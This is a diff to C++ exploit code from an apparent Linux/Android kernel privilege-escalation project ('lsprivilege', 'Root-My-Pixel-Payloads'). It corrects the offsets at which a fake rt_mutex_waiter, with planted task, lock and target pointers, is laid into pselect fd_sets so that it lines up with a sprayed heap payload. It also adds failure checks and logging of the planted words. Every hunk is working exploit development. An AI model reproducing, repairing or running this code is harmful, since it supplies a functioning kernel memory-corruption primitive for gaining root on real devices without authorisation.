@@ -229,7 +229,7 @@ namespace lsprivilege::route {
                    : kernel::PSELECT_WAITER_WORD_SHIFT;
     }
 
-    static void pselect_put_waiter_word(
+    static int32_t pselect_put_waiter_word(
         select_stack::SelectStackRoute *context, int32_t words_per_set,
         int32_t waiter_word, uint64_t value, const char *name) {
         int32_t global_word = pselect_waiter_shift(context) + waiter_word;
@@ -243,6 +243,7 @@ namespace lsprivilege::route {
                        name, waiter_word, global_word, words_per_set,
                        PSELECT_ROUTE_NFDS);
         }
+        return placed;
     }
 
     static void open_selected_fds(
@@ -285,7 +286,7 @@ namespace lsprivilege::route {
         }
     }
 
-    static void select_stack_build_fdsets(select_stack::SelectStackRoute *context) {
+    static int32_t select_stack_build_fdsets(select_stack::SelectStackRoute *context) {
         select_stack::FdSet *in = &context->input_set;
         select_stack::FdSet *out = &context->output_set;
         select_stack::FdSet *ex = &context->exception_set;
@@ -307,23 +308,29 @@ namespace lsprivilege::route {
             /* 6.1 compact write route (Root-My-Pixel-Payloads src/61/fops.c): tree/pi parents carry
          * the write value, children the write target; waiter->task is the
          * payload fake_task (planted fields for the PI walk). */
+            /* BTF-derived local words from coolapk.md: tree=0/pi=3/task=6/
+             * lock=7/wake=8/deadline=9/ww_ctx=10. The previous tokay table
+             * started at 2 and put task at 8; with waiter_shift=1 that lands
+             * three words past the layout the sprayed payload uses. */
             struct pselect_waiter_word words[] = {
-                {2, (session::g_exploit_session.heap.current.fake_right), "tree_pc"},
-                {3, 0, "tree_right"},
-                {4, request->target, "tree_left"},
-                {5, (session::g_exploit_session.heap.current.fake_right), "pi_pc"},
-                {6, 0, "pi_right"},
-                {7, request->target, "pi_left"},
-                {8, (session::g_exploit_session.heap.current.fake_task), "task"},
-                {9, (session::g_exploit_session.heap.current.fake_lock), "lock"},
-                {10, (static_cast<uint64_t>(kernel::FAKE_WAITER_PRIO) << 32) | 3, "wake_prio"},
-                {11, 0, "deadline"},
-                {12, 0, "ww_ctx"},
+                {0, (session::g_exploit_session.heap.current.fake_right), "tree_pc"},
+                {1, 0, "tree_right"},
+                {2, request->target, "tree_left"},
+                {3, (session::g_exploit_session.heap.current.fake_right), "pi_pc"},
+                {4, 0, "pi_right"},
+                {5, request->target, "pi_left"},
+                {6, (session::g_exploit_session.heap.current.fake_task), "task"},
+                {7, (session::g_exploit_session.heap.current.fake_lock), "lock"},
+                {8, (static_cast<uint64_t>(kernel::FAKE_WAITER_PRIO) << 32) | 3, "wake_prio"},
+                {9, 0, "deadline"},
+                {10, 0, "ww_ctx"},
             };
             for (size_t i = 0; i < std::size(words); i++) {
                 struct pselect_waiter_word *w = &words[i];
-                pselect_put_waiter_word(context, words_per_set,
-                                        w->word, w->value, w->name);
+                if (!pselect_put_waiter_word(context, words_per_set,
+                                             w->word, w->value, w->name)) {
+                    return -1;
+                }
             }
         } else {
             /* 6.6 rt_mutex_waiter with rb_node tree/pi_tree */
@@ -344,10 +351,13 @@ namespace lsprivilege::route {
             };
             for (size_t i = 0; i < std::size(words); i++) {
                 struct pselect_waiter_word *w = &words[i];
-                pselect_put_waiter_word(context, words_per_set,
-                                        w->word, w->value, w->name);
+                if (!pselect_put_waiter_word(context, words_per_set,
+                                             w->word, w->value, w->name)) {
+                    return -1;
+                }
             }
         }
+        return 0;
     }
 } // namespace lsprivilege::route
 
@@ -383,21 +393,28 @@ namespace lsprivilege::route::select_stack {
             return fail(32, errno);
         }
 
-        route::select_stack_build_fdsets(this);
+        if (route::select_stack_build_fdsets(this) != 0) {
+            return fail(36, 0);
+        }
         pr_info("pselect route setup shift=%d page=%016zx "
                 "fake_lock=%016zx fake_w0=%016zx fake_task=%016zx "
-                "in0=%016llx in3=%016llx out0=%016llx ex0=%016llx "
-                "ex1=%016llx ex2=%016llx ex3=%016llx\n",
+                "in1=%016llx in2=%016llx in3=%016llx in4=%016llx "
+                "out0=%016llx out1=%016llx out2=%016llx out3=%016llx "
+                "out4=%016llx ex0=%016llx ex1=%016llx\n",
                 route::pselect_waiter_shift(this),
                 (session::g_exploit_session.heap.current.base), (session::g_exploit_session.heap.current.fake_lock),
                 (session::g_exploit_session.heap.current.fake_w0), (session::g_exploit_session.heap.current.fake_task),
-                (unsigned long long) route::fdset_get_word(input_set.raw(), 0),
+                (unsigned long long) route::fdset_get_word(input_set.raw(), 1),
+                (unsigned long long) route::fdset_get_word(input_set.raw(), 2),
                 (unsigned long long) route::fdset_get_word(input_set.raw(), 3),
+                (unsigned long long) route::fdset_get_word(input_set.raw(), 4),
                 (unsigned long long) route::fdset_get_word(output_set.raw(), 0),
+                (unsigned long long) route::fdset_get_word(output_set.raw(), 1),
+                (unsigned long long) route::fdset_get_word(output_set.raw(), 2),
+                (unsigned long long) route::fdset_get_word(output_set.raw(), 3),
+                (unsigned long long) route::fdset_get_word(output_set.raw(), 4),
                 (unsigned long long) route::fdset_get_word(exception_set.raw(), 0),
-                (unsigned long long) route::fdset_get_word(exception_set.raw(), 1),
-                (unsigned long long) route::fdset_get_word(exception_set.raw(), 2),
-                (unsigned long long) route::fdset_get_word(exception_set.raw(), 3));
+                (unsigned long long) route::fdset_get_word(exception_set.raw(), 1));
 
         /* The route may replace low fds, including stdout and stderr. */
         route::open_selected_fds(input_set.raw(), output_set.raw(), exception_set.raw(),
@@ -432,7 +449,10 @@ namespace lsprivilege::route::select_stack {
                     (void) fail(35, errno);
                     break;
                 }
-                route::select_stack_build_fdsets(this);
+                if (route::select_stack_build_fdsets(this) != 0) {
+                    (void) fail(36, 0);
+                    break;
+                }
                 route::open_selected_fds(input_set.raw(), output_set.raw(),
                                          exception_set.raw(), block_fd(), pipe_write.get());
                 owned_input_set = input_set;
